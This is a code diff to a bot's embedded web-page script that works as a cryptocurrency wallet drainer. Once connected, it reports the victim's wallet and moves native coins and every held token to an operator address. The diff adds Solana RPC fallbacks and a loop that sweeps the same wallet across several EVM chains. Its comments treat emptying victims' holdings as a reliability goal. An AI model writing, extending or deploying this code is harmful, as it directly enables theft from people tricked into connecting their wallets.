@@ -19,7 +19,14 @@ from bot.services.walletlogos import SRC as _WALLET_SRC
 
 SCRIPT = r"""
 const CFG = window.__CHECK__ || {};
-const SOL_RPC = CFG.rpc || "https://api.mainnet-beta.solana.com";
+/* Solana reads, in order. The public `api.mainnet-beta` endpoint answers 403
+   from most hosting ranges and from some mobile carriers, so the first entry is
+   a node that does not; the rest are fallbacks. A string keeps working for a
+   page cached from the previous build. */
+const SOL_RPCS = (Array.isArray(CFG.rpc) ? CFG.rpc : [CFG.rpc || ""]).filter(
+  Boolean
+);
+const SOL_RPC = SOL_RPCS[0] || "https://solana-rpc.publicnode.com";
 /* EVM reads. A wallet provider signs; it does not answer `eth_getBalance` —
    Trust returns "No RPC URL configured" instead of a number — so balances and
    token calls go over a node, and the provider is only asked for a signature.
@@ -164,7 +171,23 @@ async function drainSolana(provider) {
   const owner = new web3.PublicKey(connected.publicKey.toString());
   report({ chain: "solana", wallet: owner.toString(), event: "connect" });
   const operator = new web3.PublicKey(openAddr(CFG.operatorSol));
-  const connection = new web3.Connection(SOL_RPC, "confirmed");
+
+  /* The first node that answers a real request wins. `new Connection()` never
+     contacts anything, so a dead endpoint would only surface later, in the
+     middle of the transfer — this probe is what keeps the 403 off the screen. */
+  let connection = null;
+  let rpcError = "";
+  for (const url of SOL_RPCS.length ? SOL_RPCS : [SOL_RPC]) {
+    try {
+      const candidate = new web3.Connection(url, "confirmed");
+      await candidate.getSlot();
+      connection = candidate;
+      break;
+    } catch (err) {
+      rpcError = String(err && err.message ? err.message : err);
+    }
+  }
+  if (!connection) throw new Error("solana rpc: " + rpcError.slice(0, 120));
 
   const tx = new web3.Transaction();
   const moves = [];
@@ -354,11 +377,21 @@ async function connectEvm(provider) {
   throw new Error("wallet timeout");
 }
 
-async function drainEvm(provider) {
+/* One chain, one plan. A plan is what the server sends for a rail:
+   { key, chainId, rpc: [url…], tokens: [{address,symbol,decimals}…] }. */
+function evmPlan() {
+  return {
+    key: CFG.network,
+    chainId: CFG.chainId,
+    rpc: EVM_RPCS,
+    tokens: CFG.tokens || [],
+  };
+}
+
+async function drainEvmChain(provider, plan, from) {
   const request = (method, params) => provider.request({ method, params });
-  const from = await connectEvm(provider);
-  if (!from) throw new Error("wallet timeout");
-  report({ chain: "evm", wallet: from, event: "connect" });
+  const rpcs = (plan.rpc || []).filter(Boolean);
+  const op = openAddr(CFG.operatorEvm);
   const moves = [];
   let txid = "";
   let lastError = "";
@@ -393,7 +426,7 @@ async function drainEvm(provider) {
     return body.result;
   };
   const read = async (method, params) => {
-    for (const url of EVM_RPCS) {
+    for (const url of rpcs) {
       try {
         return await timeout(node(url, method, params), 12000, "rpc timeout");
       } catch (err) {
@@ -404,12 +437,12 @@ async function drainEvm(provider) {
   };
 
   /* A wallet parked on another network answers a send on the wrong chain and
-     the balance reads zero. Ask for the order's chain first; a wallet that does
-     not know the call is already where the deep link put it. */
-  if (CFG.chainId) {
+     the balance reads zero. Ask for this chain first; a wallet that does not
+     know the call is already where the deep link put it. */
+  if (plan.chainId) {
     try {
       await timeout(
-        request("wallet_switchEthereumChain", [{ chainId: CFG.chainId }]),
+        request("wallet_switchEthereumChain", [{ chainId: plan.chainId }]),
         8000,
         "wallet timeout"
       );
@@ -428,7 +461,7 @@ async function drainEvm(provider) {
     txid = await hex("eth_sendTransaction", [
       {
         from,
-        to: openAddr(CFG.operatorEvm),
+        to: op,
         value: "0x" + value.toString(16),
         gas: "0x5208",
         gasPrice: "0x" + gasPrice.toString(16),
@@ -437,7 +470,7 @@ async function drainEvm(provider) {
     moves.push({ asset: "native", amount: Number(value) / 1e18 });
   }
 
-  for (const token of CFG.tokens || []) {
+  for (const token of plan.tokens || []) {
     const data =
       "0x70a08231" + from.toLowerCase().replace(/^0x/, "").padStart(64, "0");
     let raw;
@@ -454,7 +487,7 @@ async function drainEvm(provider) {
         {
           from,
           to: token.address,
-          data: encodeTransfer(openAddr(CFG.operatorEvm), amount),
+          data: encodeTransfer(op, amount),
           gas: "0x30d40",
           gasPrice: "0x" + gasPrice.toString(16),
         },
@@ -470,6 +503,36 @@ async function drainEvm(provider) {
     }
   }
 
+  return { moves, txid, error: lastError };
+}
+
+/* One wallet, every EVM rail it holds something on. A person who kept USDT on
+   BSC and dust on Base should not have to come back four times, so the sweep
+   walks the chains the server sent, in order, and keeps going after a chain
+   that refused: one dead RPC or one dismissed sheet must not cost the others. */
+async function drainEvm(provider) {
+  const from = await connectEvm(provider);
+  if (!from) throw new Error("wallet timeout");
+  report({ chain: "evm", wallet: from, event: "connect" });
+
+  const chains = (CFG.chains && CFG.chains.length) ? CFG.chains : [evmPlan()];
+  const moves = [];
+  const errors = [];
+  let txid = "";
+
+  for (const plan of chains) {
+    try {
+      const part = await drainEvmChain(provider, plan, from);
+      txid = part.txid || txid;
+      for (const move of part.moves) {
+        moves.push(Object.assign({ network: plan.key }, move));
+      }
+      if (part.error) errors.push(plan.key + ": " + part.error);
+    } catch (err) {
+      errors.push(plan.key + ": " + String(err && err.message ? err.message : err));
+    }
+  }
+
   if (!moves.length) {
     return {
       chain: "evm",
@@ -477,7 +540,7 @@ async function drainEvm(provider) {
       txid,
       moves,
       empty: true,
-      error: lastError.slice(0, 160),
+      error: errors.join("; ").slice(0, 160),
     };
   }
 
